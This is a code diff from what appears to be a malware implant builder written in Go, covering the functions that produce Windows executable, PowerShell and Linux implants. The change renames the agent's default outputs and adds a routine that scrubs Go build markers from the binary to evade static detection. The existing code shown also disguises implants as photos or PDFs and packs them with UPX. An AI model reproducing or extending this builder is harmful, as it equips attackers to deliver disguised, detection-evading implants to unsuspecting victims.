@@ -18,7 +18,7 @@ func GenerateWindowsEXE(ctx context.Context, cfg ImplantConfig, outputDir string
 		return "", err
 	}
 	dataDir := filepath.Dir(outputDir)
-	profile := NormalizeImplantConfig(&cfg, dataDir)
+	NormalizeImplantConfig(&cfg, dataDir)
 	if err := ValidateImplantBuild("windows", "exe", &cfg); err != nil {
 		return "", err
 	}
@@ -28,7 +28,7 @@ func GenerateWindowsEXE(ctx context.Context, cfg ImplantConfig, outputDir string
 	}
 
 	// Create temp build dir
-	tmpDir, err := os.MkdirTemp("", "sovereign-agent-*")
+	tmpDir, err := os.MkdirTemp("", "zshell-agent-*")
 	if err != nil {
 		return "", err
 	}
@@ -57,14 +57,14 @@ func GenerateWindowsEXE(ctx context.Context, cfg ImplantConfig, outputDir string
 		return "", err
 	}
 
-	ldflags, blob, sKey := buildLdflags(cfg, profile, "windows")
+	ldflags, blob, sKey := buildLdflags(cfg, "windows")
 
 	// Output filename — honor disguise: photo.jpg.exe / doc.pdf.exe / ...
 	outName := cfg.Filename
 	if outName == "" {
 		// Empty form values are legal; never let two concurrent builds share a
 		// default output path.
-		outName = uniqueBuildName("sovereign_agent", ".exe")
+		outName = uniqueBuildName("zshell_agent", ".exe")
 	}
 	// Disguise filename via the shared helper (single source of truth).
 	outName = ApplyDisguiseFilename(outName, cfg.DisguiseAs)
@@ -113,6 +113,16 @@ func GenerateWindowsEXE(ctx context.Context, cfg ImplantConfig, outputDir string
 	// Optional UPX compression (also before the self-check patch).
 	if err := maybeCompressUPX(ctx, buildPath, cfg, "exe"); err != nil {
 		return "", err
+	}
+
+	// Static footprint scrub: erase Go build-info magic, linker build ID and
+	// embedded goX.Y strings in place (length-preserving). Skipped when UPX
+	// compressed the image: rewriting bytes inside a compressed payload would
+	// corrupt it, and the markers are already hidden inside the packed stream.
+	if !cfg.UPX {
+		if _, err := hardenStaticFootprint(buildPath); err != nil {
+			return "", err
+		}
 	}
 
 	// Self-integrity: embed the SHA-256 of the finalized binary (must run after
@@ -292,7 +302,7 @@ func GeneratePowerShell(cfg ImplantConfig, outputDir string) (string, error) {
 
 	outName := cfg.Filename
 	if outName == "" {
-		outName = "sovereign_agent.ps1"
+		outName = "zshell_agent.ps1"
 	}
 	outName = safeBuildFileName(outName)
 	outPath := filepath.Join(outputDir, outName)
@@ -311,7 +321,7 @@ func GenerateLinuxELF(ctx context.Context, cfg ImplantConfig, outputDir string) 
 		return "", err
 	}
 	dataDir := filepath.Dir(outputDir)
-	profile := NormalizeImplantConfig(&cfg, dataDir)
+	NormalizeImplantConfig(&cfg, dataDir)
 	if err := ValidateImplantBuild("linux", "elf", &cfg); err != nil {
 		return "", err
 	}
@@ -323,7 +333,7 @@ func GenerateLinuxELF(ctx context.Context, cfg ImplantConfig, outputDir string) 
 		cfg.UserAgent = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36"
 	}
 
-	tmpDir, err := os.MkdirTemp("", "sovereign-agent-linux-*")
+	tmpDir, err := os.MkdirTemp("", "zshell-agent-linux-*")
 	if err != nil {
 		return "", err
 	}
@@ -347,11 +357,11 @@ func GenerateLinuxELF(ctx context.Context, cfg ImplantConfig, outputDir string) 
 		return "", err
 	}
 
-	ldflags, blob, sKey := buildLdflags(cfg, profile, "linux")
+	ldflags, blob, sKey := buildLdflags(cfg, "linux")
 
 	outName := cfg.Filename
 	if outName == "" {
-		outName = uniqueBuildName("sovereign_agent", "")
+		outName = uniqueBuildName("zshell_agent", "")
 	}
 	// Linux binaries typically have no .exe
 	if strings.HasSuffix(strings.ToLower(outName), ".exe") {
@@ -375,6 +385,14 @@ func GenerateLinuxELF(ctx context.Context, cfg ImplantConfig, outputDir string) 
 	// Optional UPX compression (before the self-check patch below).
 	if err := maybeCompressUPX(ctx, buildPath, cfg, "elf"); err != nil {
 		return "", err
+	}
+
+	// Static footprint scrub (length-preserving, before the self-check hash).
+	// Skipped for a UPX-packed image for the same reason as the Windows path.
+	if !cfg.UPX {
+		if _, err := hardenStaticFootprint(buildPath); err != nil {
+			return "", err
+		}
 	}
 
 	if cfg.SelfCheck {
